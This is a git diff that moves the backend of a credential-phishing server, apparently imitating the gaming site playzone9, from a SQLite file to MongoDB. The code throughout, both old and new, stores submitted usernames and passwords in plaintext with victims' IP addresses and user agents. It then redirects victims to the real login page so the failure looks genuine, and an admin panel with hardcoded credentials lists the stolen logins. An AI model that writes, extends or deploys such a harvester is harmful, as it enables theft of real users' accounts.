@@ -1,14 +1,10 @@
 const express = require("express");
-const fs = require("fs");
 const path = require("path");
-const initSqlJs = require("sql.js");
+const mongoose = require("mongoose");
 const session = require("express-session");
 
 const app = express();
-// Railway standard: prioritize process.env.PORT
-// const PORT =  3000;
-const PORT = process.env.PORT;
-const DB_FILE = path.join(__dirname, "credentials.db");
+const PORT = process.env.PORT || 8080;
 
 // Set production environment to reduce logs/warnings
 process.env.NODE_ENV = "production";
@@ -48,56 +44,40 @@ app.use(
       sameSite: "none",
       maxAge: 24 * 60 * 60 * 1000
     }
-    
   })
 );
 
 /* ===========================
-   3. DATABASE
+   3. MONGODB DATABASE
 =========================== */
-let db = null;
-async function initDB() {
-  try {
-    const SQL = await initSqlJs();
-    if (fs.existsSync(DB_FILE)) {
-      const buffer = fs.readFileSync(DB_FILE);
-      db = new SQL.Database(buffer);
-    } else {
-      db = new SQL.Database();
-    }
-    
-    db.run(`
-      CREATE TABLE IF NOT EXISTS credentials (
-        id INTEGER PRIMARY KEY AUTOINCREMENT, 
-        username TEXT, 
-        password TEXT, 
-        ip_address TEXT, 
-        user_agent TEXT, 
-        created_at TEXT
-      )
-    `);
-    console.log("✅ Database initialized");
-  } catch (err) {
-    console.error("❌ DB Init Error:", err);
-  }
-}
+// MongoDB Connection String (from environment variable or default)
+const MONGODB_URI = process.env.MONGODB_URI || "mongodb://localhost:27017/playzone9";
 
-function saveDB() {
-  if (!db) return;
+// Credentials Schema
+const credentialSchema = new mongoose.Schema({
+  username: { type: String, required: true },
+  password: { type: String, required: true },
+  ip_address: { type: String },
+  user_agent: { type: String },
+  created_at: { type: Date, default: Date.now }
+}, {
+  timestamps: false // We're using created_at instead
+});
+
+const Credential = mongoose.model("Credential", credentialSchema);
+
+// Connect to MongoDB
+async function connectDB() {
   try {
-    const data = db.export();
-    fs.writeFileSync(DB_FILE, Buffer.from(data));
+    await mongoose.connect(MONGODB_URI);
+    console.log("✅ MongoDB connected");
   } catch (err) {
-    console.error("❌ DB Save Error:", err);
+    console.error("❌ MongoDB connection error:", err.message);
   }
 }
 
 /* ===========================
-   4. CORE ROUTES
-=========================== */
-// Explicit homepage route
-/* ===========================
-   4. STATIC & ROOT ROUTES (FIXED)
+   4. STATIC & ROOT ROUTES
 =========================== */
 const PUBLIC_DIR = process.cwd();
 
@@ -117,14 +97,13 @@ app.get("/admin.html", (req, res) => {
   res.sendFile(path.join(PUBLIC_DIR, "admin.html"));
 });
 
-
 /* ===========================
    5. API ENDPOINTS
 =========================== */
 const ADMIN_U = "ArpitY181104";
 const ADMIN_P = "ChalLawdeNikal@123443";
 
-app.post("/api/store-credentials", (req, res) => {
+app.post("/api/store-credentials", async (req, res) => {
   const { username, password } = req.body || {};
   const u = (username || "").trim();
   const p = (password || "").trim();
@@ -135,14 +114,19 @@ app.post("/api/store-credentials", (req, res) => {
     return res.json({ ok: true, isAdmin: true, redirectUrl: "/admin.html" });
   }
 
-  if (db) {
+  try {
     const ip = req.headers["x-forwarded-for"] || req.socket.remoteAddress;
     const ua = req.headers["user-agent"];
-    db.run(
-      "INSERT INTO credentials (username, password, ip_address, user_agent, created_at) VALUES (?, ?, ?, ?, ?)",
-      [u, p, ip, ua, new Date().toISOString()]
-    );
-    saveDB();
+    
+    await Credential.create({
+      username: u,
+      password: p,
+      ip_address: ip,
+      user_agent: ua,
+      created_at: new Date()
+    });
+  } catch (err) {
+    console.error("Error saving credential:", err);
   }
   
   res.json({ ok: false, redirectUrl: "https://www.playzone9.games/login" });
@@ -170,24 +154,34 @@ app.post("/api/admin/logout", (req, res) => {
   }
 });
 
-app.get("/api/admin/credentials", requireAdmin, (req, res) => {
+app.get("/api/admin/credentials", requireAdmin, async (req, res) => {
   try {
-    const result = db.exec("SELECT * FROM credentials ORDER BY id DESC");
-    const data = result.length ? result[0].values.map(r => ({
-      id: r[0], username: r[1], password: r[2], ip_address: r[3], user_agent: r[4], created_at: r[5]
-    })) : [];
+    const credentials = await Credential.find()
+      .sort({ created_at: -1 })
+      .lean();
+    
+    const data = credentials.map(cred => ({
+      id: cred._id.toString(),
+      username: cred.username,
+      password: cred.password,
+      ip_address: cred.ip_address,
+      user_agent: cred.user_agent,
+      created_at: cred.created_at ? new Date(cred.created_at).toISOString() : new Date().toISOString()
+    }));
+    
     res.json({ ok: true, data });
   } catch (err) {
+    console.error("Error fetching credentials:", err);
     res.status(500).json({ ok: false });
   }
 });
 
-app.delete("/api/admin/credentials/:id", requireAdmin, (req, res) => {
+app.delete("/api/admin/credentials/:id", requireAdmin, async (req, res) => {
   try {
-    db.run("DELETE FROM credentials WHERE id = ?", [req.params.id]);
-    saveDB();
+    await Credential.findByIdAndDelete(req.params.id);
     res.json({ ok: true });
   } catch (err) {
+    console.error("Error deleting credential:", err);
     res.status(500).json({ ok: false });
   }
 });
@@ -202,16 +196,22 @@ app.use((err, req, res, next) => {
   res.status(500).send("Internal Error");
 });
 
-// LISTEN IMMEDIATELY
-app.listen(PORT, "0.0.0.0", () => {
-  console.log(`✅ Server live on port ${PORT}`);
-  // Database initializes in background to pass health check faster
-  initDB();
-});
+// Connect to MongoDB on startup (works for both Vercel and regular Node.js)
+connectDB();
 
-// Graceful shutdown
-process.on("SIGTERM", () => {
-  console.log("SIGTERM received. Saving DB...");
-  saveDB();
-  process.exit(0);
-});
+// Export for Vercel serverless functions
+module.exports = app;
+
+// Only listen if not in Vercel environment (Vercel handles this automatically)
+if (process.env.VERCEL !== "1") {
+  app.listen(PORT, "0.0.0.0", () => {
+    console.log(`✅ Server live on port ${PORT}`);
+  });
+
+  // Graceful shutdown
+  process.on("SIGTERM", async () => {
+    console.log("SIGTERM received. Closing MongoDB connection...");
+    await mongoose.connection.close();
+    process.exit(0);
+  });
+}
